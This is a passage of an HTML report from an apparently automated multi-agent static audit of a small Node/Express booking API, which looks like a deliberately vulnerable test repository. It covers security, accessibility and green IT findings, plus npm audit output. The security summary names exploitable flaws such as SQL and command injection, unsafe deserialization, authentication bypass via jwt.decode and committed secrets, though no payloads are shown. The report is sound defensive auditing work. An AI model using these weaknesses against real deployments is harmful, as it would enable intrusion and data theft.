+<tbody><tr><td>REJ-01</td><td>Security</td><td>morgan 1.9.0 has critical log injection and code injection advisories</td><td><code>package.json:19</code></td><td><p>server.js line 22 uses morgan(&quot;dev&quot;), which logs only method, URL, status, response time and content length, not :remote-user or quoted header fields, so the claimed log forging path through the Authorization header does not exist. The &quot;critical code injection&quot; advisory is not supported by anything in the repository.</p></td></tr><tr><td>REJ-02</td><td>Green IT</td><td>Static exports served without a Cache-Control policy</td><td><code>src/server.js:28</code></td><td><p>The finding is speculative in its green impact: express.static already sends an ETag and revalidates, the export files are rarely fetched, and the finding itself concedes that the cache lifetime must stay short. It also duplicates the same line-28 location as SEC-09 on a different axis, with no meaningful waste demonstrated.</p></td></tr></tbody>
+</table></div>
+<h2>Method and limits</h2>
+<ol>
+<li><strong>Inventory</strong> (code, no model): file tree, weight and dimensions of the files, detection of generated code, npm manifests, <code>gitleaks</code> and <code>npm audit</code>.</li>
+<li><strong>One agent per axis</strong>: each one explores the repository on its own with read tools and a checklist taken from the standards (RGAA/WCAG, OWASP, RGESN/CNUMR).</li>
+<li><strong>Verification</strong>: an automatic check finds each quoted extract in its file and realigns the line number; then a contradicting agent reads the code again and confirms, corrects or rejects each finding.</li>
+<li><strong>Report</strong>: sorted by axis and severity, with a summary written from the retained findings only.</li>
+</ol>
+<p>The audit is static: the code is neither run nor rendered in a browser. Contrasts are computed from the colors declared in the CSS, and weights are those of the repository files, not those of a loaded page. The values of the quoted secrets are masked.</p>
+
+<details class="card"><summary>Accessibility agent summary</summary><p>## Accessibility audit summary</p><p>**Scope.** This repository is a Node/Express JSON API. Its only interface artefact is <code>src/templates/confirmation.html</code>, an HTML email built by <code>src/utils/mail.js</code> (<code>confirmation()</code>) and sent from <code>src/routes/reservations.js</code> after each reservation. I read that template in full, plus the code that renders or triggers it (<code>mail.js</code>, <code>reservations.js</code>, <code>server.js</code>, <code>export.js</code>, <code>preferences.js</code>, <code>jobs/rappels.js</code>). No HTML pages, forms, scripts, stylesheets or UI components exist elsewhere, so the forms, keyboard, ARIA, live-region and motion checks do not apply. The other routes return JSON only and were not read line by line, since they fall outside the accessibility axis.</p><p>**Pre-scan items, checked in the file:**<br>- Missing <code>lang</code> on <code>&lt;html&gt;</code>: confirmed (finding 4).<br>- Missing <code>&lt;title&gt;</code>: confirmed (finding 5).<br>- No landmarks and no headings: confirmed. Reported only as the heading finding (finding 7), since landmarks are not meaningful in a single-message email.<br>- Logo <code>&lt;img&gt;</code> without alt: confirmed (finding 1).<br>- &quot;cliquez ici&quot; link: confirmed (finding 2).<br>- Contrast: the pre-scan checked 0 pairs. I computed the footer pair myself: #bbbbbb on #ffffff gives about 1.92:1, which fails 4.5:1 (finding 3).</p><p>**Additional problems found by reading the code:**<br>- Reservation status shown only by an orange colour swatch (finding 6, WCAG 1.4.1).</p><p>**Findings reported (7):**<br>1. Logo image without alt (major, RGAA 1.1)<br>2. Non-descriptive link &quot;cliquez ici&quot; (major, RGAA 6.1)<br>3. Footer contrast 1.92:1 (major, RGAA 3.2)<br>4. Status conveyed by colour only (major, RGAA 3.1)<br>5. Missing <code>lang</code> attribute (major, RGAA 8.3)<br>6. Missing <code>&lt;title&gt;</code> (minor, RGAA 8.5)<br>7. Reservation number not a heading (minor, RGAA 9.1)</p><p>**Not reported, and why:**<br>- The template uses a layout <code>&lt;table&gt;</code> without <code>role=&quot;presentation&quot;</code>. This is standard practice for HTML emails, and I judged its impact too low to report.<br>- Viewport and zoom checks do not apply to an email.</p><p>**Not verifiable without rendering:**<br>- How the email actually renders in Outlook, Gmail or Apple Mail, and whether they strip the inline styles, which would change the status and contrast findings.<br>- Whether the remote logo loads and whether the reading order holds in a screen reader.<br>- The contrast of the title and body text: the colours used there (#333333 on white and the dark blue header) look compliant, but I did not compute them since the pre-scan did not list them.</p></details><details class="card"><summary>Security agent summary</summary><p>The audit is complete. I recorded 43 findings on the security axis: 14 critical, 14 major and 15 minor. Every source file on this axis was read in full, along with <code>.env</code>, <code>.env.example</code>, <code>.gitignore</code>, <code>.gitattributes</code>, the Dockerfile, <code>package.json</code> and the README. <code>exports/.gitkeep</code> is an empty placeholder.</p><p>**What I examined**<br>- **Secrets:** the committed <code>.env</code> holds a real JWT secret and SMTP password. <code>mail.js</code> and <code>auth.js</code> also fall back to hardcoded secrets. gitleaks missed all of them.<br>- **Injection:** SQL concatenation in login (<code>auth.js</code>) and in the public salle search (<code>salles.js</code>). Shell command built from user input in the export archive (<code>export.js</code>). Path traversal in both the read and the write of export files. Unsafe deserialization of the <code>prefs</code> cookie with <code>node-serialize</code>, which runs on every request.<br>- **Authentication and sessions:** <code>jwt.decode</code> is used instead of <code>jwt.verify</code>, which allows a complete authentication bypass. Passwords are hashed with unsalted MD5. No login throttling. No JWT expiration. The login response returns the password hash. Plaintext passwords are logged at registration.<br>- **Access control:** no ownership check on reservation read, update and delete. Mass assignment on PUT lets any user change status, price and owner. The export directory is published without authentication with directory listing enabled.<br>- **Configuration:** stack traces returned to clients, wildcard CORS with credentials, no helmet, 50 MB body limit, SMTP without enforced TLS.<br>- **Container:** <code>.env</code> copied into the image (no <code>.dockerignore</code>), unpinned <code>node:latest</code>, root user, dev server as the entry point.<br>- **Dependencies:** one finding per vulnerable direct dependency, with its line in <code>package.json</code> (12 findings). Also a missing lockfile.</p><p>**What I could not verify without running the code**<br>- Whether the <code>.env</code> file is actually in the git index. The inventory lists it as a repository file and <code>.gitignore</code> does not exclude it, but I could not run git to confirm.<br>- Whether the exploits work as written: the SQL injection payloads, the <code>node-serialize</code> payload, the command injection and the traversal depend on the runtime and the installed versions. I did not run the server.<br>- Whether <code>sqlite3</code> 4.0.6 and <code>node-serialize</code> install and run on a current Node version.<br>- Whether the <code>/api/export</code> routes are reachable through the same server without other middleware. I read the routes and <code>server.js</code> and found no other gate.</p><p>**Points I noticed but did not report**<br>- The password reset (<code>/mot-de-passe-oublie</code>) sends a token that is never stored or checked, and no reset route exists. The flow is non-functional rather than an exploitable flaw, so I left it out.<br>- Registration has no password policy and no e-mail format check.<br>- <code>dotenv</code> is required in <code>server.js</code> but not declared in <code>package.json</code>. This is a functional defect, not a security one.<br>- The <code>prefs</code> cookie writer (<code>ecrire</code>) is never called, so the cookie has no HttpOnly, Secure or SameSite flags. Since nothing sets it, I did not report it.</p></details><details class="card"><summary>Green IT agent summary</summary><p>## Green IT audit summary</p><p>**Examined:** I read every source file in full: <code>server.js</code>, <code>db.js</code>, the four route files, the middleware, <code>rappels.js</code>, <code>mail.js</code>, <code>preferences.js</code>, the e-mail template, <code>package.json</code>, the <code>Dockerfile</code>, <code>.gitignore</code>, <code>.gitattributes</code> and <code>.env.example</code>. I also checked each declared dependency against the <code>require()</code> calls. This repository is an API only, so the client-side checks (images, fonts, third-party scripts, polling from the browser, scroll listeners) do not apply. There is no CI configuration to review.</p><p>**Reported:** 20 findings, 9 major and 11 minor, grouped as follows.<br>- **Server queries and jobs:** the room listing runs an N+1 query per room and returns the full reservation history with no limit. The reminder job polls every 10 seconds, loads the whole table each time and runs an extra user query per row. <code>salle_id</code> and <code>debut</code> have no index.<br>- **Exports:** the archive loads the whole table and builds the CSV by repeated concatenation. Exports accumulate without deletion, and both the write and the download use synchronous file I/O.<br>- **Delivery:** there is no compression middleware, and static exports have no <code>Cache-Control</code> lifetime.<br>- **Dependencies:** <code>request</code> is declared but never imported. <code>nodemon</code> is in <code>dependencies</code>. <code>lodash</code> is installed in full for one call. There is no lockfile.<br>- **Docker:** <code>node:latest</code> is an unpinned full image with a single stage. <code>COPY . .</code> runs before the install, and there is no <code>.dockerignore</code>. The container runs <code>nodemon</code>.<br>- **Repository:** the generated export files are not ignored by git.</p><p>Several findings describe the work done per request or per job. The severity follows the impact on each run, not on a measured weight.</p><p>**Not verified (needs running the code or measuring):**<br>- The actual size of the Docker image and of <code>node_modules</code>, which requires building the image.<br>- The real cost of the N+1 queries and of the 10-second job, which depends on the data volume. I did not measure timings.<br>- The <code>sqlite3@4.0.6</code> native build, which may compile from source on a modern Node and add build tooling to the image. This needs a build to confirm.<br>- The weight of the remote logo in the e-mail template. The file is not in the repository, so I could not check it against the 180 px display width.<br>- Whether the export files are deleted outside the code, for example by a cron job or a volume.</p><p>**Outside my axis, passed to the other agents:**<br>- <code>dotenv</code> is required in <code>server.js</code> but not declared in <code>package.json</code>.<br>- <code>.env</code> holds a JWT secret and an SMTP password, which are committed.<br>- The <code>prefs</code> cookie is passed to <code>node-serialize.unserialize</code>, which can execute code. This runs on every request.<br>- SQL is built by string concatenation in the login, search and archive routes.<br>- The JSON body limit is 50 MB.<br>- The password hashing uses MD5.<br>- The reset-password route uses an unauthenticated token that is never stored.</p></details>
+<p class="muted">Cost of the audit: 86 model requests in 256 s, 833,596 input tokens (including 577,491 read from the cache) and 123,774 output tokens.</p>
+<details class="card"><summary>Inventory given to the agents</summary><pre><code>Repository: audit-02-api-node (commit 1f7f724)
+19 files, 16.0 kB in total (excluding .git and node_modules).
+
+## Files
+- .env — 230 B, 8 lines
+- .env.example — 114 B, 8 lines
+- .gitattributes — 60 B, 5 lines
+- .gitignore — 20 B, 3 lines
+- Dockerfile — 95 B, 9 lines
+- exports/.gitkeep — 0 B, 1 lines
+- package.json — 697 B, 28 lines
+- README.md — 1.1 kB, 38 lines
+- src/db.js — 1.1 kB, 43 lines
+- src/jobs/rappels.js — 875 B, 27 lines
+- src/middleware/authentification.js — 638 B, 21 lines
+- src/routes/auth.js — 1.8 kB, 50 lines
+- src/routes/export.js — 1.3 kB, 38 lines
+- src/routes/reservations.js — 2.0 kB, 60 lines
+- src/routes/salles.js — 1.2 kB, 40 lines
+- src/server.js — 1.6 kB, 51 lines
+- src/templates/confirmation.html — 1.1 kB, 32 lines
+- src/utils/mail.js — 1.6 kB, 43 lines
+- src/utils/preferences.js — 541 B, 18 lines
+
+## npm manifests
+- package.json (reservsalles-api) — lockfile MISSING
+  - dependencies: body-parser@1.18.2, cookie-parser@1.4.3, cors@2.8.4, express@4.16.0, jsonwebtoken@8.5.0, lodash@4.17.11, moment@2.24.0, morgan@1.9.0, node-serialize@0.0.4, nodemailer@6.4.2, nodemon@2.0.2, request@2.88.0, serve-index@1.9.1, sqlite3@4.0.6
+  - devDependencies: none
+
+## gitleaks (secret detection)
+No secret detected by gitleaks (which does not prove there is none).
+
+## npm audit (known vulnerabilities of the dependencies)
+Direct dependencies (declared in the package.json):
+- body-parser &lt;=1.20.8 — high — body-parser vulnerable to denial of service when url encoding is enabled; body-parser vulnerable to denial of service when invalid limit value silently disables size enforcement; body-parser vulnerable to Denial of Service via trailing bytes after a compressed request body; via qs — fix: express@4.22.3 [package.json]
+- cookie-parser 1.0.1 - 1.4.6 — low — via cookie — fix: cookie-parser@1.4.7 [package.json]
+- express &lt;=4.21.2 || 5.0.0-alpha.1 - 5.0.0 — high — express vulnerable to XSS via response.redirect(); Express.js Open Redirect in malformed URLs; via body-parser; via cookie — fix: express@4.22.3 [package.json]
+- jsonwebtoken &lt;=8.5.1 — high — jsonwebtoken unrestricted key type could lead to legacy keys usage ; jsonwebtoken&#39;s insecure implementation of key retrieval function could lead to Forgeable Public/Private Tokens from RSA to HMAC; jsonwebtoken vulnerable to signature validation bypass due to insecure default algorithm in jwt.verify() — fix: jsonwebtoken@9.0.3 (major version bump) [package.json]
+- lodash &lt;=4.17.23 — critical — Command Injection in lodash; Prototype Pollution in lodash; Regular Expression Denial of Service (ReDoS) in lodash; lodash vulnerable to Code Injection via `_.template` imports key names — fix: lodash@4.18.1 [package.json]
+- moment &lt;=2.29.3 — high — Path Traversal: &#39;dir/../../filename&#39; in moment.locale; Moment.js vulnerable to Inefficient Regular Expression Complexity — fix: moment@2.31.0 [package.json]
+- morgan &lt;=1.12.0 — critical — Code Injection in morgan; morgan vulnerable to Log Forging via unneutralized control characters in :remote-user; morgan vulnerable to Log Forging via unescaped Unicode line separators; morgan vulnerable to Log Injection via unescaped double quote in quoted log fields — fix: morgan@1.12.1 [package.json]
+- node-serialize * — critical — Code Execution through IIFE in node-serialize — no fix published [package.json]
+- nodemailer &lt;=10.1.3 — critical — Header injection in nodemailer; Command injection in nodemailer; nodemailer ReDoS when trying to send a specially crafted email; Nodemailer: Email to an unintended domain can occur due to Interpretation Conflict — fix: nodemailer@10.6.3 (major version bump) [package.json]
+- nodemon 1.3.5 - 2.0.16 || 2.0.18 — moderate — via update-notifier — fix: nodemon@2.0.22 [package.json]
+- request * — critical — Server-Side Request Forgery in Request; via form-data; via qs; via tough-cookie — fix: sqlite3@4.2.0 [package.json]
+- sqlite3 2.2.0 - 5.0.2 — high — via node-pre-gyp; via request — fix: sqlite3@4.2.0 [package.json]
+Vulnerable transitive dependencies (pulled by the previous ones): boxen (high), cookie (low), cross-spawn (critical), execa (high), form-data (critical), got (moderate), latest-version (moderate), node-pre-gyp (high), on-headers (low), package-json (moderate), path-to-regexp (high), qs (high), send (low), serve-static (low), tar (critical), term-size (high), tough-cookie (moderate), update-notifier (high), uuid (moderate).
+
+## Accessibility pre-scan
+Static pre-scan computed by code, for the accessibility agent. These are starting points: check each one in the file before reporting it, and look for what a static scan cannot see. Headings inside a template loop are counted once.
+
+### Pages (templates assembled with their includes)
+- src/templates/confirmation.html
+  - &lt;html lang&gt;: MISSING (src/templates/confirmation.html:2)
+  - &lt;title&gt;: MISSING
+  - landmarks: none (no &lt;main&gt;)
+  - headings: none; 0 h1
+  - skip link as first link: no
+
+### Elements and focus
+- src/templates/confirmation.html:10 — img without alt — &lt;img src=&quot;https://reservsalles.villebrune.example/img/logo-mairie.png&quot;&gt; has no alt attribute
+- src/templates/confirmation.html:21 — unclear link text — &lt;a&gt; text &quot;cliquez ici&quot; does not make sense out of context
+
+### Contrast (WCAG 1.4.3, computed from the declared CSS colors: 0 text/background pair(s) checked)
+No pair below the required ratio.</code></pre></details>
+</main>
+</body>
+</html>
